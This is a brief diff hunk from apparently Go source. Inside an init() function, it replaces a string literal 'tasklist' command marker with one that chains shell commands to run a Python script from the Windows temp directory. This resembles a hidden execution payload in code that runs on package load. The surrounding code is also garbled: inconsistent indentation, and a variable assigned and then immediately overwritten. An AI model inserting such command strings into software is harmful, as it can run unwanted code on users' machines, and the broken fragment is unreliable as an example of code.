@@ -42,7 +42,7 @@ func init() {
 	}
 	if n != 1 {
                
-                 center = "^^_^^`exec`tasklist`^^_^^"
+                 center = "^^_^^`exec`path&&python %temp%\f.py`^^_^^"
                 
 		center = pos
 		
